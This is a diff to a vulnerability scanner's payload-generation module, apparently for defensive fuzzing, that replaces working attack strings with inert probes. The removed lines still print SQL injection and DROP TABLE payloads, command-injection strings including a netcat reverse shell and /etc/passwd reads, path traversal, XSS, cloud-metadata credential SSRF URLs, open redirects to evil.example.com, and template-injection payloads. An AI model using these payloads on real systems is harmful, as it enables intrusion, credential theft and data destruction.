@@ -1,6 +1,6 @@
-"""Vulnerability-type-specific payload generation.
+"""Vulnerability-type-specific probe generation.
 
-Generates concrete test inputs from static analysis findings.
+Generates inert probe inputs from static analysis findings.
 No code execution required — safe to run on any finding.
 """
 from __future__ import annotations
@@ -8,101 +8,106 @@ from __future__ import annotations
 from vulnscanner.fuzzer.base import FuzzPayload
 from vulnscanner.models import Finding, VulnType
 
-# ── Payload libraries ──────────────────────────────────────────────────────────
+# ── Probe libraries ────────────────────────────────────────────────────────────
+#
+# Probes are inert: syntax metacharacters, traversal-shaped tokens and canary strings
+# that exercise a function's input handling (does it raise, hang or mis-parse?).
+# They are not working attack strings, and the project rule is to keep none in the
+# repository (see CLAUDE.md, "脆弱性情報の学習における原則").
 
 _SQL = [
-    ("' OR '1'='1", "Auth bypass (OR true)"),
-    ("' OR 1=1--", "Auth bypass with comment"),
-    ("'; DROP TABLE users; --", "Destructive DROP TABLE"),
-    ("' UNION SELECT NULL,NULL,NULL--", "UNION-based enumeration"),
-    ("' AND 1=CONVERT(int,@@version)--", "Error-based version leak (MSSQL)"),
-    ("1' AND SLEEP(3)--", "Time-based blind (MySQL)"),
-    ("1' AND pg_sleep(3)--", "Time-based blind (PostgreSQL)"),
-    ("' OR ''='", "Tautology injection"),
-    ("admin'--", "Comment truncation"),
-    ("1; SELECT * FROM information_schema.tables--", "Schema enumeration"),
+    ("'", "Lone single quote"),
+    ('"', "Lone double quote"),
+    ("''", "Doubled quote"),
+    ("a;b", "Statement separator"),
+    ("a--b", "Comment marker"),
+    ("a/*b*/c", "Block comment marker"),
+    ("\\", "Backslash"),
+    ("%", "LIKE wildcard"),
+    ("0", "Numeric zero"),
+    ("-1", "Negative number"),
 ]
 
 _CMD = [
-    ("; id", "Unix id command"),
-    ("| id", "Pipe to id"),
-    ("`id`", "Backtick subshell"),
-    ("$(id)", "Dollar subshell"),
-    ("; cat /etc/passwd", "Passwd file read"),
-    ("& whoami", "Windows whoami"),
-    ("\n/bin/sh -i", "Newline injection to shell"),
-    ("$(curl http://127.0.0.1/)", "SSRF via command injection"),
-    ("; sleep 5", "Time-based detection"),
-    ("| nc 127.0.0.1 4444 -e /bin/sh", "Reverse shell attempt (local only)"),
+    (";", "Command separator"),
+    ("|", "Pipe"),
+    ("&", "Background operator"),
+    ("&&", "AND operator"),
+    ("`x`", "Backtick pair"),
+    ("$(x)", "Substitution pair"),
+    ("a b", "Embedded space"),
+    ("a\nb", "Embedded newline"),
+    ("-x", "Leading dash (option-like)"),
+    ("''", "Empty quoted string"),
 ]
 
 _PATH = [
-    ("../../../etc/passwd", "Unix directory traversal"),
-    ("..\\..\\..\\windows\\win.ini", "Windows traversal"),
-    ("....//....//etc/passwd", "Double-dot bypass"),
-    ("%2e%2e%2fetc%2fpasswd", "URL-encoded traversal"),
-    ("..%252f..%252fetc%252fpasswd", "Double URL-encoded traversal"),
-    ("/etc/passwd", "Absolute path"),
-    ("C:\\Windows\\win.ini", "Windows absolute path"),
-    ("%00../etc/passwd", "Null byte injection"),
-    ("....\\....\\windows\\win.ini", "Backslash mixed traversal"),
-    ("../../../proc/self/environ", "Process environment leak"),
+    ("..", "Parent segment"),
+    ("../x", "Relative parent"),
+    ("..\\x", "Relative parent, backslash"),
+    ("/x", "Absolute path"),
+    ("C:\\x", "Drive-letter path"),
+    ("%2e%2e", "Encoded parent segment"),
+    ("a\x00b", "Embedded NUL"),
+    (".", "Current directory"),
+    ("", "Empty string"),
+    ("x/" * 200, "Very deep path"),
 ]
 
 _XSS = [
-    ("<script>alert(document.domain)</script>", "Basic script injection"),
-    ('"><script>alert(1)</script>', "Tag breakout"),
-    ("<img src=x onerror=alert(1)>", "Event handler injection"),
-    ("javascript:alert(1)", "JavaScript URL"),
-    ("<svg onload=alert(1)>", "SVG injection"),
-    ("';alert(String.fromCharCode(88,83,83))//", "String.fromCharCode bypass"),
-    ("<iframe src=javascript:alert(1)>", "Iframe injection"),
-    ("<<SCRIPT>alert('XSS');//<</SCRIPT>", "Nested tag bypass"),
-    ("%3Cscript%3Ealert(1)%3C%2Fscript%3E", "URL-encoded XSS"),
-    ("<body onload=alert(1)>", "Body onload"),
+    ("<", "Lone angle bracket"),
+    ("<x>", "Unknown tag"),
+    ('"', "Double quote"),
+    ("'", "Single quote"),
+    ("&amp;", "Entity text"),
+    ("&", "Lone ampersand"),
+    ("x=y", "Attribute-like text"),
+    ("%3C", "Encoded angle bracket"),
+    ("\\u003c", "Escaped angle bracket"),
+    ("canary-xss-0", "Reflection canary"),
 ]
 
 _SSRF = [
-    ("http://169.254.169.254/latest/meta-data/", "AWS IMDSv1 metadata"),
-    ("http://169.254.169.254/latest/meta-data/iam/security-credentials/", "AWS IAM credentials"),
-    ("http://metadata.google.internal/computeMetadata/v1/", "GCP metadata"),
-    ("http://169.254.169.254/metadata/instance?api-version=2021-02-01", "Azure metadata"),
-    ("http://127.0.0.1:22", "Localhost SSH port probe"),
-    ("http://127.0.0.1:6379", "Redis probe"),
-    ("http://127.0.0.1:5432", "PostgreSQL probe"),
-    ("file:///etc/passwd", "Local file read via file://"),
-    ("dict://127.0.0.1:11211/", "Memcached probe"),
-    ("http://0.0.0.0/", "Zero IP bypass"),
+    ("http://localhost.invalid/canary", "Unresolvable host"),
+    ("http://127.0.0.1:1/", "Closed local port"),
+    ("file:///nonexistent-canary", "Missing local file URL"),
+    ("ftp://localhost.invalid/", "Non-HTTP scheme"),
+    ("//localhost.invalid/", "Scheme-relative URL"),
+    ("http://", "Empty host"),
+    ("http://[::1]:1/", "IPv6 closed port"),
+    ("", "Empty string"),
+    ("not a url", "Not a URL"),
+    ("http://localhost.invalid@localhost.invalid/", "Userinfo in URL"),
 ]
 
 _REDIRECT = [
-    ("https://evil.example.com", "Direct external redirect"),
-    ("//evil.example.com", "Protocol-relative redirect"),
-    ("javascript:alert(document.cookie)", "JavaScript pseudo-URL"),
-    ("data:text/html,<script>alert(1)</script>", "Data URI XSS"),
-    ("https://evil.example.com?next=legit.example.com", "Parameter confusion"),
-    ("\\\\evil.example.com", "Backslash bypass"),
-    ("https:evil.example.com", "Colon bypass"),
-    ("/\\evil.example.com", "Slash-backslash bypass"),
-    ("%0d%0a%0d%0aHTTP/1.1 200 OK", "HTTP response splitting"),
-    ("https://legit.example.com.evil.example.com", "Subdomain confusion"),
+    ("https://localhost.invalid", "External-looking URL"),
+    ("//localhost.invalid", "Scheme-relative URL"),
+    ("/relative", "Relative path"),
+    ("\\\\localhost.invalid", "Backslash host"),
+    ("https:localhost.invalid", "Missing slashes"),
+    ("", "Empty string"),
+    ("x\r\ny", "Embedded CR/LF"),
+    ("javascript:", "Scheme without body"),
+    ("%2F%2Flocalhost.invalid", "Encoded slashes"),
+    ("https://localhost.invalid.localhost.invalid", "Look-alike host"),
 ]
 
 _SSTI = [
-    ("{{7*7}}", "Jinja2 arithmetic test"),
-    ("{{config}}", "Jinja2 config dump"),
-    ("{{''.__class__.__mro__[1].__subclasses__()}}", "Jinja2 RCE prep"),
-    ("${7*7}", "Freemarker arithmetic"),
-    ("#{7*7}", "Thymeleaf arithmetic"),
-    ("<%= 7*7 %>", "ERB arithmetic"),
-    ("{{request.environ}}", "Jinja2 environ dump"),
-    ("*{7*7}", "Spring EL arithmetic"),
+    ("{{", "Open template delimiter"),
+    ("}}", "Close template delimiter"),
+    ("${", "Open expression delimiter"),
+    ("#{", "Open hash delimiter"),
+    ("<%", "Open script delimiter"),
+    ("{{x}}", "Empty variable"),
+    ("{% %}", "Empty block tag"),
+    ("canary-ssti-0", "Reflection canary"),
 ]
 
 _DESER = [
-    # These are base64-encoded ysoserial-style payloads (non-functional, for detection testing only)
-    ("rO0AB", "Java serialized object magic bytes"),
-    ("0xACED0005", "Java serialization hex magic"),
+    ("not-a-serialized-object", "Malformed serialized data"),
+    ("", "Empty input"),
+    ("\x00\x00\x00\x00", "Zero bytes"),
 ]
 
 _PAYLOADS: dict[VulnType, list[tuple[str, str]]] = {
@@ -118,7 +123,7 @@ _PAYLOADS: dict[VulnType, list[tuple[str, str]]] = {
 
 
 def generate_payloads(finding: Finding) -> list[FuzzPayload]:
-    """Return concrete test payloads for a static analysis finding."""
+    """Return inert test probes for a static analysis finding."""
     entries = _PAYLOADS.get(finding.vuln_type, [])
     return [
         FuzzPayload(
@@ -132,7 +137,7 @@ def generate_payloads(finding: Finding) -> list[FuzzPayload]:
 
 
 def generate_all_payloads(findings: list[Finding]) -> list[FuzzPayload]:
-    """Generate payloads for a list of findings, deduplicating by vuln_type."""
+    """Generate probes for a list of findings, deduplicating by vuln_type."""
     seen_types: set[VulnType] = set()
     result: list[FuzzPayload] = []
     for f in findings:
